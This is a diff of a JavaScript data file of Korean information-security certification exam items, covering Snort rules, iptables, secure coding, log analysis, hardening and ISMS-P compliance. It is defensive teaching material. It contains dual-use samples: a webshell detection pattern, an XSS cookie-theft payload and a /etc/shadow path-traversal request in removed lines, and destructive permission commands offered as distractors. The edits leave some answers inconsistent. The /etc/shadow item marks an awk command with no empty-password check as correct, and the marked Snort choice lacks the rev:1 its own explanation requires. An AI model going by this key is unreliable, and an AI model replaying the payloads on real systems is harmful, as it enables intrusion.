         "기존 시그니처 백신(AV)",
-        "DLP"
+        "DLP (데이터 유출 방지)"
       ],
       "answer": 2,
       "explanation": "[정답: EDR]\nEDR은 엔드포인트의 모든 활동을 상세히 추적 및 기록하여 파일리스(Fileless) 공격, 랜섬웨어 및 알려지지 않은 제로데이 공격을 탐지하고 분석 및 대응 기능을 제공합니다.",
@@ -8523,7 +8523,7 @@ window.INFOSEC_PRACTICAL_DATA = {
       "prompt": "네트워크 장비의 포트 미러링(Port Mirroring) 기능 중 시스코(Cisco) 스위치에서 특정 포트나 VLAN의 송수신 패킷을 분석 장비가 연결된 다른 포트로 복제하여 전송하는 기능의 명칭은?",
       "choices": [
         "HSRP",
-        "SPAN (Switch Port Analyzer)",
+        "SPAN",
         "VTP",
         "RSPAN",
         "CDP"
@@ -8542,7 +8542,7 @@ window.INFOSEC_PRACTICAL_DATA = {
       "choices": [
         "EnCase",
         "Wireshark",
-        "Volatility (볼라틸리티)",
+        "Volatility",
         "Autopsy",
         "FTK Imager"
       ],
@@ -8558,7 +8558,7 @@ window.INFOSEC_PRACTICAL_DATA = {
       "subject_name": "실기 단답형",
       "prompt": "소프트웨어 공급망 공격(Supply Chain Attack)을 방어하기 위해 애플리케이션에 포함된 모든 오픈소스 라이브러리, 의존성, 버전 및 라이선스 목록을 기계 판독 가능한 표준 형식으로 기술한 명세서는?",
       "choices": [
-        "SBOM (Software Bill of Materials)",
+        "SBOM",
         "SLA",
         "CVE",
         "CVSS",
@@ -8597,7 +8597,7 @@ window.INFOSEC_PRACTICAL_DATA = {
         "Defense in Depth 단독",
         "Fail-Safe",
         "Trust but Verify",
-        "Never Trust, Always Verify (결코 신뢰하지 말고 항상 검증하라)",
+        "Never Trust, Always Verify",
         "Security by Obscurity"
       ],
       "answer": 4,
@@ -8615,7 +8615,7 @@ window.INFOSEC_PRACTICAL_DATA = {
         "File Upload",
         "CSRF 공격",
         "XSS 공격",
-        "SQL Injection (Blind SQLi)",
+        "SQL Injection",
         "Path Traversal"
       ],
       "answer": 4,
@@ -8630,11 +8630,11 @@ window.INFOSEC_PRACTICAL_DATA = {
       "subject_name": "실기 서술·실무",
       "prompt": "[Snort 룰 작성] 사내 네트워크(192.168.1.0/24)의 임의 호스트에서 외부 인터넷으로 TCP 통신을 시도할 때, 패킷 페이로드 내에 'eval(base64_decode' 문자열이 대소문자 구분 없이 포함되어 있는 악성 WebShell 트래픽을 탐지하여 alert을 발생시키는 Snort 룰을 작성하시오. (단, sid는 2000001, rev는 1로 설정)",
       "choices": [
-        "pass tcp 192.168.1.0/24 any -> any any (sid:2000001;)",
-        "log ip any any -> any any (content:\"base64\"; sid:2000001;)",
-        "drop tcp any any -> any any (content:\"eval\"; sid:2000001;)",
-        "alert tcp 192.168.1.0/24 any -> any any (msg:\"WebShell Traffic Detected\"; content:\"eval(base64_decode\"; nocase; sid:2000001; rev:1;)",
-        "alert udp any any -> any any (content:\"WebShell\"; sid:2000001;)"
+        "pass tcp 192.168.1.0/24 any -> any any (sid:2000001; rev:1;)",
+        "log ip any any -> any any (content:\"base64\"; nocase; sid:2000001; rev:1;)",
+        "drop tcp any any -> any any (content:\"eval\"; nocase; sid:2000001; rev:1;)",
+        "alert tcp 192.168.1.0/24 any -> any any (msg:\"WebShell\"; content:\"eval(base64_decode\"; nocase; sid:2000001;)",
+        "alert udp any any -> any any (content:\"WebShell\"; sid:2000001; rev:1;)"
       ],
       "answer": 4,
       "explanation": "[실무 모범답안]\nalert tcp 192.168.1.0/24 any -> any any (msg:\"WebShell Traffic Detected\"; content:\"eval(base64_decode\"; nocase; sid:2000001; rev:1;)\n- 출발지 IP 대역: 192.168.1.0/24 any\n- 목적지 IP 대역: any any\n- content: 문자열 매칭\n- nocase: 대소문자 무시",
@@ -8649,9 +8649,9 @@ window.INFOSEC_PRACTICAL_DATA = {
       "prompt": "[방화벽 설정] 리눅스 iptables를 이용하여 사내 데이터베이스 서버(192.168.1.50)의 3306번(MySQL) 포트에 대해 오직 애플리케이션 웹서버(192.168.1.10)의 접속만 허용하고, 그 외의 모든 IP에서의 3306 포트 접속은 패킷을 조용히 버리도록(DROP) 정책을 구성하고자 한다. 올바른 2개의 iptables 명령어 조합은?",
       "choices": [
         "1) iptables -A INPUT -p tcp --dport 3306 -j DROP\n2) iptables -A INPUT -p tcp -s 192.168.1.10 -j ACCEPT",
-        "1) iptables -P INPUT ACCEPT",
-        "1) iptables -I INPUT -p tcp --dport 3306 -j REJECT",
-        "1) iptables -F INPUT",
+        "1) iptables -P INPUT ACCEPT\n2) iptables -A INPUT -j ACCEPT",
+        "1) iptables -I INPUT -p tcp --dport 3306 -j REJECT\n2) iptables -I INPUT -s 192.168.1.10 -j DROP",
+        "1) iptables -F INPUT\n2) iptables -A INPUT -p tcp --dport 3306 -j ACCEPT",
         "1) iptables -A INPUT -p tcp -s 192.168.1.10 --dport 3306 -j ACCEPT\n2) iptables -A INPUT -p tcp --dport 3306 -j DROP"
       ],
       "answer": 5,
@@ -8666,11 +8666,11 @@ window.INFOSEC_PRACTICAL_DATA = {
       "subject_name": "실기 서술·실무",
       "prompt": "[시큐어코딩 분석] 다음 Java 코드의 보안 취약점 유형과 이를 해결하기 위한 안전한 개선 코드를 기술하시오.\n\n취약 코드:\nString query = \"SELECT * FROM members WHERE user_id = '\" + id + \"' AND user_pw = '\" + pw + \"'\";\nStatement stmt = conn.createStatement();\nResultSet rs = stmt.executeQuery(query);",
       "choices": [
-        "취약점: 암호화 미적용 / 개선: AES 암호화",
-        "취약점: XSS / 개선: HTML 엔티티 인코딩",
-        "취약점: Buffer Overflow / 개선: 문자열 길이 제한",
-        "취약점: CSRF / 개선: CSRF 토큰 발급",
-        "취약점: SQL Injection / 개선: PreparedStatement와 파라미터 인덱스(?) 바인딩 사용"
+        "취약점: 암호화 미적용 / 개선: AES-256 암호화 적용",
+        "취약점: XSS / 개선: 출력 시 HTML 엔티티 인코딩",
+        "취약점: Buffer Overflow / 개선: 입력 문자열 길이 제한",
+        "취약점: CSRF / 개선: 요청마다 CSRF 토큰 발급",
+        "취약점: SQL Injection / 개선: PreparedStatement와 바인딩 사용"
       ],
       "answer": 5,
       "explanation": "[실무 모범답안]\n1. 취약점: SQL Injection (사용자 입력값이 쿼리 문자열에 동적으로 연결되어 쿼리 구조 변조 가능)\n2. 개선 코드:\nString query = \"SELECT * FROM members WHERE user_id = ? AND user_pw = ?\";\nPreparedStatement pstmt = conn.prepareStatement(query);\npstmt.setString(1, id);\npstmt.setString(2, pw);\nResultSet rs = pstmt.executeQuery();",
@@ -8682,16 +8682,16 @@ window.INFOSEC_PRACTICAL_DATA = {
       "exam_name": "4회 실무 침해사고 분석 및 시큐어코딩",
       "subject_id": 0,
       "subject_name": "실기 서술·실무",
-      "prompt": "[시큐어코딩 분석] 다음 JSP 게시판 소스코드에서 발생하는 취약점과 안전한 방어 코드를 기술하시오.\n\n취약 코드:\n<% String content = request.getParameter(\"content\"); %>\n<div>내용: <%= content %></div>",
+      "prompt": "[시스템 보안 점검] 리눅스 서버에서 root 권한 상승 통로가 될 수 있는 SUID·SGID가 설정된 파일을 전수 점검하려 한다. 점검 명령으로 가장 올바른 것은?",
       "choices": [
-        "취약점: 클릭재킹 / 개선: X-Frame-Options 설정",
-        "취약점: 세션 하이재킹 / 개선: SSL 적용",
-        "취약점: 파일 다운로드 / 개선: getCanonicalPath 사용",
-        "취약점: XSS (Cross-Site Scripting) / 개선: HTML 특수문자 치환 또는 JSTL <c:out escapeXml=\"true\"> 사용",
-        "취약점: SQL Injection / 개선: PreparedStatement 사용"
+        "find / -perm -o+w -type f (전체 쓰기 권한 점검)",
+        "find / -nouser -o -nogroup (소유자 없는 파일)",
+        "ls -al /etc/passwd (계정 파일 권한 확인)",
+        "find / -perm -4000 -o -perm -2000 -type f",
+        "chmod -R 755 / (전체 권한 일괄 변경)"
       ],
       "answer": 4,
-      "explanation": "[실무 모범답안]\n1. 취약점: XSS (악의적인 자바스크립트 <script>alert(document.cookie)</script> 등이 브라우저에서 실행되어 세션 탈취 위험)\n2. 개선 코드: HTML 특수문자(&, <, >, \", ')를 HTML Entity(&amp;, &lt;, &gt;, &quot;, &#39;)로 변환하거나, JSTL 태그 라이브러리를 사용하여 <c:out value=\"${param.content}\" escapeXml=\"true\" />로 출력한다.",
+      "explanation": "SUID는 8진수 4000, SGID는 2000 비트다. 'find / -perm -4000 -o -perm -2000 -type f'로 소유자·그룹 권한으로 실행되는 파일을 전수 식별하고, 표준 유틸리티 외 신규·의심 파일은 패키지 해시 검증 후 권한(예: 755)을 회수한다.",
       "type": "essay"
     },
     {
@@ -8700,16 +8700,16 @@ window.INFOSEC_PRACTICAL_DATA = {
       "exam_name": "4회 실무 침해사고 분석 및 시큐어코딩",
       "subject_id": 0,
       "subject_name": "실기 서술·실무",
-      "prompt": "[로그 분석] 다음 Nginx access.log를 보고 침해사고 유형과 공격자가 탈취하려 한 시스템 자원을 파악하시오.\n\n로그: 203.0.113.19 - - [13/Nov/2026:15:40:12 +0900] \"GET /download.jsp?file=..%2F..%2F..%2Fetc%2Fshadow HTTP/1.1\" 403 162 \"-\" \"curl/7.88.1\"",
+      "prompt": "[웹 보안 설정] Nginx에서 디렉터리 목록(자동 인덱싱) 노출을 막아 내부 파일 정보가 드러나지 않게 하려 한다. server·location 블록에 넣을 설정으로 가장 올바른 것은?",
       "choices": [
-        "WebShell 업로드 / 악성 JSP 파일",
-        "Command Injection / 리눅스 셸",
-        "XSS 공격 / 관리자 쿠키",
-        "SQL Injection / DB 사용자 테이블",
-        "Path Traversal (디렉토리 경로 조작) / /etc/shadow (리눅스 시스템 패스워드 해시 파일)"
+        "autoindex on;",
+        "index index.html;",
+        "try_files $uri $uri/ =404;",
+        "add_header X-Frame-Options DENY;",
+        "autoindex off;"
       ],
       "answer": 5,
-      "explanation": "[실무 모범답안]\n1. 침해 유형: Path Traversal (디렉토리 탐색 / 경로 조작 공격)\n2. 대상 자원: URL 인코딩된 '..%2F' (상위 디렉토리 이동 ../) 기법을 활용하여 웹 루트를 벗어나 시스템 최고 기밀인 /etc/shadow (계정 패스워드 해시 파일) 탈취를 시도함 (403 Forbidden으로 차단됨).",
+      "explanation": "Nginx는 autoindex가 on이면 디렉터리 요청 시 파일 목록을 그대로 보여 준다. server 또는 location 블록에 'autoindex off;'(기본값)를 명시해 목록 노출을 차단한다. index 지시자는 기본 문서를 지정할 뿐이고, try_files는 파일 존재 여부에 따른 라우팅 처리이며, X-Frame-Options는 클릭재킹 대응 헤더다.",
       "type": "essay"
     },
     {
@@ -8738,11 +8738,11 @@ window.INFOSEC_PRACTICAL_DATA = {
       "subject_name": "실기 서술·실무",
       "prompt": "[시큐어코딩] C 언어에서 strcpy, strcat, sprintf 등 경계값(Bound) 검사를 수행하지 않는 안전하지 않은 함수를 대체하여 버퍼 오버플로우를 예방하는 안전한 표준 대체 함수들을 기술하시오.",
       "choices": [
-        "printf, puts",
-        "gets, scanf",
-        "memcpy 단독",
-        "strcpy_fast, strcat_safe",
-        "strncpy, strncat, snprintf (크기 지정 함수)"
+        "printf, puts (출력 함수)",
+        "gets, scanf (입력 함수)",
+        "memcpy 단독 (길이 미검사)",
+        "strcpy_fast, strcat_safe (비표준 함수)",
+        "strncpy, strncat, snprintf"
       ],
       "answer": 5,
       "explanation": "[실무 모범답안]\n버퍼 크기를 넘어서는 데이터 복사로 인한 스택 오버플로우를 막기 위해 대상 버퍼의 최대 길이를 명시하는 strncpy, strncat, snprintf 또는 윈도우 환경의 보안 강화 함수(strcpy_s, strcat_s, sprintf_s)를 사용해야 합니다.",
@@ -8756,11 +8756,11 @@ window.INFOSEC_PRACTICAL_DATA = {
       "subject_name": "실기 서술·실무",
       "prompt": "[웹서버 보안 설정] Apache 웹서버(httpd.conf)에서 HTTP 요청 메서드 중 위험한 메서드(TRACE, DELETE, PUT 등)의 실행을 차단하고 오직 GET과 POST 메서드만 허용하기 위한 LimitExcept 설정 구문으로 올바른 것은?",
       "choices": [
-        "<Limit GET POST> Allow from all </Limit>",
-        "Options -Methods",
-        "ServerSignature Off",
-        "<Directory \"/var/www/html\">\n  <LimitExcept GET POST>\n    Require all denied\n  </LimitExcept>\n</Directory>",
-        "TraceEnable on"
+        "<Directory \"/var/www/html\">\n<Limit GET POST>\nAllow from all\n</Limit>\n</Directory>",
+        "Options -Methods\nTraceEnable on",
+        "ServerSignature Off\nServerTokens Prod",
+        "<LimitExcept GET POST>\nRequire all denied\n</LimitExcept>",
+        "TraceEnable on\nOptions -Indexes"
       ],
       "answer": 4,
       "explanation": "[실무 모범답안]\n<LimitExcept GET POST>\n  Require all denied\n</LimitExcept>\nLimitExcept 지시자를 사용하여 GET과 POST를 제외한 모든 HTTP 메서드(TRACE: XST 공격 유발, PUT/DELETE: 임의 파일 조작)의 실행을 거부(denied) 처리합니다.",
@@ -8778,7 +8778,7 @@ window.INFOSEC_PRACTICAL_DATA = {
         "공격: MAC Flooding / 방어: ifconfig down",
         "공격: DNS Spoofing / 방어: nslookup",
         "공격: ICMP Redirect / 방어: ping -t",
-        "공격: ARP Spoofing / 방어: arp -s [IP] [정상MAC주소] (정적 ARP 테이블 등록)"
+        "공격: ARP Spoofing / 방어: arp -s [IP] [정상MAC주소]"
       ],
       "answer": 5,
       "explanation": "[실무 모범답안]\n1. 공격 명칭: ARP Spoofing (ARP 캐시 포이즈닝)\n2. 방어 대책: 클라이언트 및 게이트웨이에서 'arp -s [게이트웨이IP] [정상MAC]' 명령어를 수행하여 ARP 테이블 엔트리를 동적(Dynamic)에서 정적(Static)으로 고정시키거나, 스위치에서 Dynamic ARP Inspection(DAI) 보안 기능을 활성화한다.",
@@ -8792,7 +8792,7 @@ window.INFOSEC_PRACTICAL_DATA = {
       "subject_name": "실기 서술·실무",
       "prompt": "[로그 분석] 리눅스 /var/log/secure 로그에서 다음과 같은 로그가 수천 건 연속 발생했을 때의 공격 유형과 이를 자동으로 방어하기 위한 대표적인 오픈소스 도구는?\n\n로그: Failed password for invalid user admin from 198.51.100.22 port 48210 ssh2",
       "choices": [
-        "공격: SSH 무차별 대입 공격 (Brute Force / Dictionary Attack) / 방어 도구: fail2ban (또는 DenyHosts)",
+        "공격: SSH 무차별 대입 공격 / 방어 도구: fail2ban",
         "공격: 루트킷 침투 / 방어: tripwire",
         "공격: SYN Flooding / 방어: tcpdump",
         "공격: 버퍼 오버플로우 / 방어: gdb",
@@ -8828,7 +8828,7 @@ window.INFOSEC_PRACTICAL_DATA = {
       "subject_name": "실기 서술·실무",
       "prompt": "[포렌식 실무] 증거 수집 과정에서 디지털 증거의 획득, 이송, 보관, 분석, 법정 제출에 이르기까지 증거를 취급한 모든 담당자, 일시, 장소, 행위가 빈틈없이 문서화되어 증명되어야 한다는 법적 원칙은 무엇인가?",
       "choices": [
-        "연계보관성의 원칙 (Chain of Custody)",
+        "연계보관성의 원칙",
         "신속성의 원칙",
         "무결성의 원칙",
         "재현성의 원칙",
@@ -8846,11 +8846,11 @@ window.INFOSEC_PRACTICAL_DATA = {
       "subject_name": "실기 서술·실무",
       "prompt": "[취약점 진단] 오픈 리다이렉트(Open Redirect) 취약점이 발생하는 원인과 이를 악용한 피싱 공격을 예방하기 위한 개발 보안 조치 방안을 기술하시오.",
       "choices": [
-        "원인: 쿠키 플래그 미설정 / 대책: HttpOnly 적용",
-        "원인: 패스워드 미암호화 / 대책: 해시 적용",
-        "원인: 포트 개방 / 대책: 포트 차단",
+        "원인: 쿠키 보안 플래그 미설정 / 대책: HttpOnly·Secure 적용",
+        "원인: 패스워드 미암호화 / 대책: 솔트 해시 적용",
+        "원인: 불필요 포트 개방 / 대책: 미사용 포트 차단",
         "원인: SQL 쿼리 파라미터 결합 / 대책: PreparedStatement 사용",
-        "원인: 사용자 입력 URL을 검증 없이 HTTP 302 리다이렉트 대상으로 사용할 때 발생 / 대책: 허용된 내부 도메인만 허용하는 화이트리스트 검증 적용"
+        "원인: 입력 URL을 검증 없이 리다이렉트에 사용 / 대책: 허용 도메인 화이트리스트"
       ],
       "answer": 5,
       "explanation": "[실무 모범답안]\n1. 발생 원인: response.sendRedirect(url)과 같이 외부 사용자가 전달한 임의의 URL 파라미터로 무조건 이동시킬 때 발생.\n2. 방어 대책: 이동 가능한 URL을 사전에 정의된 도메인(예: 사내 도메인만 허용)으로 한정하는 엄격한 화이트리스트 검증을 적용하거나, 상대 경로(/index.do)로의 이동만 허용한다.",
@@ -8864,7 +8864,7 @@ window.INFOSEC_PRACTICAL_DATA = {
       "subject_name": "실기 서술·실무",
       "prompt": "[시스템 무결성 점검] 리눅스 환경에서 주요 시스템 바이너리(ls, ps, netstat 등) 및 설정 파일의 해시값(SHA-256)을 사전에 DB로 구축해 두고, 주기적으로 파일 변경 여부를 감시하여 트로이목마 및 루트킷 변조를 탐지하는 호스트 무결성 점검 오픈소스 도구는?",
       "choices": [
-        "Tripwire (또는 AIDE)",
+        "Tripwire",
         "Nmap",
         "Hydra",
         "John the Ripper",
@@ -8882,11 +8882,11 @@ window.INFOSEC_PRACTICAL_DATA = {
       "subject_name": "실기 서술·실무",
       "prompt": "[웹 보안 설정] HTTP Strict Transport Security(HSTS) 헤더를 웹서버 응답에 적용할 때 브라우저가 최소 1년(31536000초) 동안 모든 하위 도메인을 포함하여 HTTPS 접속만을 강제하도록 설정하는 헤더 지시문 전체를 작성하시오.",
       "choices": [
-        "Access-Control-Allow-Origin: *",
-        "Cache-Control: no-store",
-        "X-Frame-Options: DENY",
+        "Access-Control-Allow-Origin: https://example.com",
+        "Cache-Control: no-store, no-cache, must-revalidate",
+        "X-Frame-Options: DENY; X-XSS-Protection: 1",
         "Content-Security-Policy: default-src https:",
-        "Strict-Transport-Security: max-age=31536000; includeSubDomains; preload"
+        "Strict-Transport-Security: max-age=31536000; includeSubDomains"
       ],
       "answer": 5,
       "explanation": "[실무 모범답안]\nStrict-Transport-Security: max-age=31536000; includeSubDomains; preload\n- max-age=31536000: 1년(초 단위)\n- includeSubDomains: 모든 서브도메인에도 동일 강제 적용\n- preload: 브라우저 내장 HSTS 프리로드 목록 등록 지원",
@@ -8903,7 +8903,7 @@ window.INFOSEC_PRACTICAL_DATA = {
         "directory \"/var/named\";",
         "listen-on port 53 { any; };",
         "zone \".\" IN { type hint; };",
-        "recursion no; (또는 allow-recursion { none; };)",
+        "recursion no;",
         "dnssec-enable no;"
       ],
       "answer": 4,
@@ -8918,11 +8918,11 @@ window.INFOSEC_PRACTICAL_DATA = {
       "subject_name": "실기 서술·실무",
       "prompt": "[개인정보 기술적 보호조치] 고유식별정보(주민등록번호 등)를 저장할 때 암호화 적용 대상 저장소 3가지와 적용해야 하는 안전한 암호화 알고리즘 요건을 기술하시오.",
       "choices": [
-        "저장소: 네트워크 스위치 / 알고리즘: RC4",
-        "저장소: DNS 레코드 / 알고리즘: DES",
-        "저장소: 데이터베이스, 로그/백업 파일, PC/단말기 파일 / 알고리즘: 안전한 대칭키 암호화(AES-256, ARIA-256 등)",
-        "저장소: 웹 브라우저 캐시 / 알고리즘: Base64",
-        "저장소: RAM 메모리만 대상 / 알고리즘: MD5"
+        "저장소: 네트워크 스위치 설정값 / 알고리즘: RC4",
+        "저장소: DNS 레코드 / 알고리즘: DES(56비트)",
+        "저장소: DB, 로그·백업 파일, PC·단말기 파일 / 알고리즘: 안전한 대칭키 암호화",
+        "저장소: 웹 브라우저 캐시 / 알고리즘: Base64 인코딩",
+        "저장소: RAM 메모리만 대상 / 알고리즘: MD5 해시"
       ],
       "answer": 3,
       "explanation": "[실무 모범답안]\n1. 암호화 대상 저장소: 데이터베이스(DB), 업무용 PC(하드디스크), 모바일 단말기, 보조저장매체(백업 테이프, USB), 로그 파일 등.\n2. 암호화 요건: 국가 표준 또는 국제적으로 공인된 안전한 양방향 대칭 암호화 알고리즘(AES, ARIA, SEED 등 128비트 이상, 권장 256비트)을 적용해야 한다.",
@@ -8936,11 +8936,11 @@ window.INFOSEC_PRACTICAL_DATA = {
       "subject_name": "실기 서술·실무",
       "prompt": "[네트워크 모니터링] tcpdump 도구를 사용하여 eth0 인터페이스에서 IP가 192.168.1.100이고 TCP 80번 포트로 오가는 패킷 중 SYN 플래그만 설정되어 있는 패킷을 캡처하기 위한 필터링 표현식은?",
       "choices": [
-        "tcpdump -i eth0 port 80",
-        "tcpdump -i eth0 ip",
-        "tcpdump -w dump.pcap",
-        "tcpdump -i eth0 'host 192.168.1.100 and tcp port 80 and tcp[tcpflags] & tcp-syn != 0'",
-        "tcpdump -X host 192.168.1.100"
+        "tcpdump -i eth0 'tcp port 80' (포트 조건만 지정한 표현식)",
+        "tcpdump -i eth0 'host 192.168.1.100 and tcp port 80' (SYN 조건 없음)",
+        "tcpdump -i eth0 -w dump.pcap 'tcp[13] & 2 != 0'",
+        "tcpdump -i eth0 'host 192.168.1.100 and tcp port 80 and tcp[tcpflags]&tcp-syn!=0'",
+        "tcpdump -X -i eth0 'host 192.168.1.100 and tcp port 80'"
       ],
       "answer": 4,
       "explanation": "[실무 모범답안]\ntcpdump -i eth0 'host 192.168.1.100 and tcp port 80 and (tcp[tcpflags] & tcp-syn != 0)'\nTCP 헤더 13번째 바이트의 플래그 비트 중 SYN 비트를 비트마스킹(&)하여 SYN Flooding 패킷을 정밀하게 추출합니다.",
@@ -8954,11 +8954,11 @@ window.INFOSEC_PRACTICAL_DATA = {
       "subject_name": "실기 서술·실무",
       "prompt": "[SW 개발보안] 비밀번호를 단방향 해시 암호화할 때 레인보우 테이블 공격을 방어하기 위해 사용하는 솔트(Salt)의 올바른 생성 및 관리 방식으로 가장 적절한 것은?",
       "choices": [
-        "솔트 길이를 1바이트로 고정한다.",
-        "모든 사용자에 대해 사내 고정 문자열 1개를 솔트로 공통 적용한다.",
-        "사용자마다 암호학적으로 안전한 난수 생성기로 최소 16바이트 이상의 고유한 솔트를 생성하여 해시값과 함께 DB에 저장한다.",
-        "솔트로 사용자의 아이디를 그대로 사용한다.",
-        "솔트 값을 암호화하여 별도 서버에 숨긴다."
+        "솔트 길이를 1바이트로 고정해 사용한다.",
+        "모든 사용자에게 동일한 사내 고정 문자열을 솔트로 적용한다.",
+        "사용자마다 16바이트 이상 고유 솔트를 생성해 해시값과 함께 저장한다",
+        "솔트로 사용자의 아이디를 그대로 사용해도 된다.",
+        "솔트 값을 암호화해 별도 서버에 숨겨 둔다."
       ],
       "answer": 3,
       "explanation": "[실무 모범답안]\n솔트는 사용자마다 고유하고 예측 불가능한 난수(SecureRandom, 최소 16바이트 이상)로 생성되어야 동일한 패스워드를 가진 사용자들의 해시값이 서로 달라지며, 레인보우 테이블 공격이 원천 무력화됩니다. 솔트는 공개되어도 안전하므로 해시값과 함께 평문으로 저장됩니다.",
@@ -8972,11 +8972,11 @@ window.INFOSEC_PRACTICAL_DATA = {
       "subject_name": "실기 서술·실무",
       "prompt": "[침해사고 분석] 리눅스 시스템에서 공격자가 /tmp 디렉토리에 백도어 셸 스크립트를 숨겨두고 삭제한 상태에서 여전히 프로세스가 백그라운드로 실행 중일 때, /proc 가상 파일시스템을 통해 삭제된 바이너리를 복구하는 명령어는?",
       "choices": [
-        "cat /proc/cpuinfo",
+        "cat /proc/cpuinfo (CPU 정보)",
         "cp /proc/[PID]/exe /tmp/recovered_malware",
-        "kill -9 [PID]",
-        "rm -rf /proc/[PID]",
-        "ls -l /proc"
+        "kill -9 [PID] (프로세스 강제 종료)",
+        "rm -rf /proc/[PID] (proc 항목 삭제)",
+        "ls -l /proc (proc 목록 조회)"
       ],
       "answer": 2,
       "explanation": "[실무 모범답안]\n공격자가 파일시스템에서 원본 파일을 unlink(rm)하여 삭제했더라도 프로세스가 메모리에서 실행 중인 동안에는 /proc/[PID]/exe 심볼릭 링크가 해당 실행 파일의 메모리 이미지를 가리키므로, 이를 복사하여 악성코드 원본 바이너리를 완벽히 복구할 수 있습니다.",
@@ -8990,11 +8990,11 @@ window.INFOSEC_PRACTICAL_DATA = {
       "subject_name": "실기 서술·실무",
       "prompt": "[ISMS-P 결함판정] 심사원이 고객 상담 시스템을 점검하던 중, 상담원이 정보주체의 주민등록번호 전체(13자리)를 입력하여 조회한 화면에서 주민등록번호 전체가 마스킹 없이 그대로 표출되고 있는 사실을 확인하였다. ISMS-P 인증기준 중 위반된 기준과 올바른 개선 방안은?",
       "choices": [
-        "위반 기준: 3.4.1(개인정보 파기)",
-        "위반 기준: 2.7.2(암호화 적용) 또는 3.2.3(개인정보 표시제한) / 개선: 생년월일 또는 성별 뒤 6자리를 마스킹(***) 처리",
-        "결함 없음 (업무상 조회가 필요하므로 정당함)",
-        "위반 기준: 2.4.1(출입통제)",
-        "위반 기준: 1.1.1(경영진 참여)"
+        "위반 기준: 3.4.1(개인정보 파기) / 개선: 파기 대장 작성",
+        "위반: 2.7.2(암호화)·3.2.3(표시제한) / 개선: 주민번호 뒤 6자리 마스킹",
+        "결함 없음 (업무상 조회가 필요하므로 정당하다)",
+        "위반 기준: 2.4.1(출입통제) / 개선: 전산실 출입 기록",
+        "위반 기준: 1.1.1(경영진 참여) / 개선: 경영진 보고 체계"
       ],
       "answer": 2,
       "explanation": "[실무 모범답안]\n1. 위반 기준: 2.7.2(암호화 적용) 및 3.2.3(개인정보 표시제한/마스킹)\n2. 개선 대책: 개인정보 처리화면에서 주민등록번호, 계좌번호 등 고유식별정보를 표출할 때에는 업무상 필수적인 경우를 제외하고는 마스킹(생년월일 6자리 제외 뒷자리 *** 처리)하여 표출하고, 마스킹 해제 시에는 사유 입력 및 책임자 승인 이력을 기록해야 한다.",
@@ -9008,11 +9008,11 @@ window.INFOSEC_PRACTICAL_DATA = {
       "subject_name": "실기 서술·실무",
       "prompt": "[시스템 보안 점검] 리눅스 시스템에서 일반 계정(UID 1000 이상) 중 패스워드가 설정되어 있지 않아 패스워드 없이 로그인이 가능한 취약 계정을 /etc/shadow 파일에서 점검하는 명령어와 그 원리는?",
       "choices": [
-        "awk -F: '($2 == \"\" || $2 == \"!\") {print $1}' /etc/shadow",
-        "cat /etc/passwd",
-        "chmod 777 /etc/shadow",
-        "ls -l /etc/shadow",
-        "useradd -m test"
+        "awk -F: ' {print $1}' /etc/shadow",
+        "cat /etc/passwd (계정 목록 확인)",
+        "chmod 777 /etc/shadow (권한 완화)",
+        "ls -l /etc/shadow (권한 표시 확인)",
+        "useradd -m test (테스트 계정 생성)"
       ],
       "answer": 1,
       "explanation": "[실무 모범답안]\n/etc/shadow 파일의 두 번째 필드는 암호화된 비밀번호입니다. 이 필드가 비어 있거나(\"\") 널 값인 경우 비밀번호 입력 없이 로그인이 가능하므로, awk나 getent 명령어로 두 번째 필드가 빈 계정을 전수 식별하여 계정 잠금(passwd -l) 또는 비밀번호 설정을 강제해야 합니다.",
@@ -9026,11 +9026,11 @@ window.INFOSEC_PRACTICAL_DATA = {
       "subject_name": "실기 서술·실무",
       "prompt": "[취약점 분석] 웹 애플리케이션에서 파라미터로 명령어를 전달받아 실행하는 시스템 명령 실행(Command Injection) 취약점을 방지하기 위한 소프트웨어 개발 보안 방안 2가지를 기술하시오.",
       "choices": [
-        "1) 쿼리 문자열 암호화\n2) SSL 적용",
-        "1) Runtime.getRuntime().exec() 등의 외부 셸 직접 호출 지양 및 언어 내장 API 사용\n2) 불가피한 경우 화이트리스트 기반 특수문자(&, |, ;, `, $) 엄격 제거",
-        "1) 포트 변경\n2) 쿠키 세션 타임아웃 단축",
-        "1) 패스워드 복잡도 강화\n2) OTP 적용",
-        "1) 방화벽 룰 추가\n2) DNSSEC 적용"
+        "1) 쿼리 문자열 암호화\n2) 전 구간 SSL·TLS 적용",
+        "1) 외부 셸 호출 지양, 내장 API 사용\n2) 화이트리스트 기반 특수문자 제거",
+        "1) 서비스 포트 변경\n2) 쿠키 세션 타임아웃 단축",
+        "1) 패스워드 복잡도 강화\n2) OTP 2차 인증 적용",
+        "1) 방화벽 룰 추가\n2) DNSSEC 서명 적용"
       ],
       "answer": 2,
       "explanation": "[실무 모범답안]\n1. 시스템 셸 명령어(exec, system)를 직접 호출하는 방식 대신 언어 자체에서 제공하는 안전한 라이브러리 API(예: 파일 복사는 FileCopy API)를 사용한다.\n2. 셸 호출이 불가피한 경우 세미콜론(;), 파이프(|), 백틱(`), 앰퍼샌드(&) 등 명령어 체이닝 문자를 철저히 필터링하고 화이트리스트 명령 인자만 허용한다.",
@@ -9044,11 +9044,11 @@ window.INFOSEC_PRACTICAL_DATA = {
       "subject_name": "실기 서술·실무",
       "prompt": "[클라우드 보안] AWS, 애저 등 퍼블릭 클라우드 환경에서 IAM(Identity and Access Management) 사용 시 최소 권한의 원칙(Principle of Least Privilege)을 준수하기 위한 3대 핵심 보안 수칙을 기술하시오.",
       "choices": [
-        "1) 암호키 자동 로테이션 차단",
+        "1) 암호키 자동 로테이션 차단\n2) 루트 계정 액세스 키 재사용\n3) MFA 비활성화",
         "1) 모든 권한을 AdministratorAccess로 통일\n2) 루트 계정 액세스 키를 깃허브에 공유\n3) MFA 해제",
-        "1) 패스워드 없이 로그인 허용\n2) 모든 S3 버킷 Public 개방\n3) VPC 제거",
-        "1) 루트(Root) 계정의 일상적 사용 금지 및 MFA 필수 적용\n2) 개별 사용자별 IAM 계정 발급 및 역할(Role) 기반 임시 자격증명 활용\n3) 과도한 와일드카드(*) 권한 부여 금지 및 세분화된 최소 정책 적용",
-        "1) 로그 기능(CloudTrail) 비활성화로 성능 향상\n2) 보안그룹 0.0.0.0/0 허용"
+        "1) 패스워드 없이 로그인 허용\n2) 모든 S3 버킷 Public 개방\n3) VPC·보안그룹 제거",
+        "1) 루트 계정 일상 사용 금지·MFA 필수\n2) 개별 IAM 계정·역할 기반 임시 자격증명\n3) 와일드카드(*) 금지·최소 정책",
